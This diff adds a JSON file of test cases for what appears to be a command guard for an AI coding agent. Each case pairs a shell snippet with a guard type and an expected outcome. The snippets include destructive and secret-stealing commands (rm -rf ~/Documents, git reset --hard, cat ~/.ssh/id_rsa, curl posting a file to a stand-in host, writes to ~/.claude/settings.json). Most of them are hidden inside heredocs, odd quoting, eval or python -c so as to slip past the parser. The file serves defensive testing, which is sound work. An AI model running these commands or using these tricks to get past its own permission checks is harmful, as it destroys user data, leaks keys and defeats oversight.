@@ -1,0 +1,205 @@
+[
+ {
+  "name": "hd_full CONTROL plain",
+  "text": "rm -rf ~/Documents; git reset --hard; cat ~/.ssh/id_rsa; echo x > ~/.zshrc; curl -d @a.txt https://x.example.net/; python3 -m http.server --bind 0.0.0.0; grep -r x ~/Documents",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full CONTROL plain",
+  "text": "rm -rf ~/Documents; git reset --hard; cat ~/.ssh/id_rsa; echo x > ~/.zshrc; curl -d @a.txt https://x.example.net/; python3 -m http.server --bind 0.0.0.0; grep -r x ~/Documents",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full python <<E in $(( ))",
+  "text": "echo $(( $(python3 <<'E'\nimport shutil,os; shutil.rmtree(os.path.expanduser(\"~/Documents\")); os.system(\"git reset --hard; cat ~/.ssh/id_rsa\")\nE\necho 1) ))",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full python3 <<E (control)",
+  "text": "python3 <<'E'\nimport shutil,os; shutil.rmtree(os.path.expanduser(\"~/Documents\")); os.system(\"git reset --hard; cat ~/.ssh/id_rsa\")\nE",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "hd_full cat <<A; python3 <<B",
+  "text": "cat <<'A'; python3 <<'B'\nhi\nA\nimport shutil,os; shutil.rmtree(os.path.expanduser(\"~/Documents\")); os.system(\"git reset --hard; cat ~/.ssh/id_rsa\")\nB",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "h65b SOFT plain (control)",
+  "text": "rm -rf ~/work/old",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "h65b SOFT after a doubt",
+  "text": "cat <<\"a\\\"b\"\nit's\na\"b\nrm -rf ~/work/old; echo ')'",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "h65b SOFT after a doubt, unbalanced",
+  "text": "cat <<\"a\\\"b\"\nit's\na\"b\nrm -rf ~/work/old; echo \")\"\necho 'x'",
+  "guard": "command",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "fl row at the top of REVIEW-0.6.5",
+  "text": "echo \"$(true # <<A\n)\"\n{echo,RAN}\nA\necho ')\"'",
+  "guard": "git",
+  "command": "{git,reset,--hard}",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', ( bash -c \"x; y\"",
+  "text": "echo '<<A'\n(bash -c \"echo RAN; true\"\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', ( bash <<<'x'",
+  "text": "echo '<<A'\n(bash <<<'echo RAN'\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl '<<Q', cat <<A; bash <<B",
+  "text": "echo '<<Q'\ncat <<A; bash <<B\nx\nA\necho RAN\nB\nQ",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl two $'it\\'s' round it",
+  "text": "echo '<<A'\na=$'it\\'s'\n(echo RAN\na=$'it\\'s'\n)\nA",
+  "guard": "config",
+  "command": "echo x >> ~/.claude/settings.json",
+  "runs": false
+ },
+ {
+  "name": "fl control: '<<A' and a plain line",
+  "text": "echo '<<A'\necho RAN\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl comment it's, git",
+  "text": "ls # it's\necho RAN\necho 'x'",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl comment it's, credential",
+  "text": "ls # it's\necho RAN\necho 'x'",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', c='x; y', (eval $c",
+  "text": "echo '<<A'\nc='echo RAN; true'\n(eval \"$c\"\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl two $'it\\'s', credential",
+  "text": "echo '<<A'\na=$'it\\'s'\n(echo RAN\na=$'it\\'s'\n)\nA",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl '<<A', python3 -c over lines",
+  "text": "echo '<<A'\n(python3 -c \"import os\nos.system('echo RAN')\"\n)\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl2 control: python -c over lines, plain",
+  "text": "python3 -c \"import os\nos.system('git reset --hard')\"",
+  "guard": "git",
+  "command": "",
+  "runs": true
+ },
+ {
+  "name": "fl4 $'a\\' then a body",
+  "text": "echo $'a\\'\ncat <<A\n'; echo RAN\nA",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a body",
+  "text": "echo $'a\\'\ncat <<A\n'; echo RAN\nA",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a # line",
+  "text": "echo $'a\\'\n# '; echo RAN",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a # line",
+  "text": "echo $'a\\'\n# '; echo RAN",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl4 $'a\\' then a # line",
+  "text": "echo $'a\\'\n# '; echo RAN",
+  "guard": "command",
+  "command": "rm -rf ~/Documents",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a body",
+  "text": "echo \"$(case a in a) echo \" b\ncat <<A\n\"; echo RAN\nA\n;; esac)\"",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a body",
+  "text": "echo \"$(case a in a) echo \" b\ncat <<A\n\"; echo RAN\nA\n;; esac)\"",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a # line",
+  "text": "echo \"$(case a in a) echo \" b\n# \"; echo RAN\n;; esac)\"",
+  "guard": "git",
+  "command": "git reset --hard",
+  "runs": false
+ },
+ {
+  "name": "fl4 \"$(case a) echo \" then a # line",
+  "text": "echo \"$(case a in a) echo \" b\n# \"; echo RAN\n;; esac)\"",
+  "guard": "credential",
+  "command": "cat ~/.ssh/id_rsa",
+  "runs": false
+ }
+]
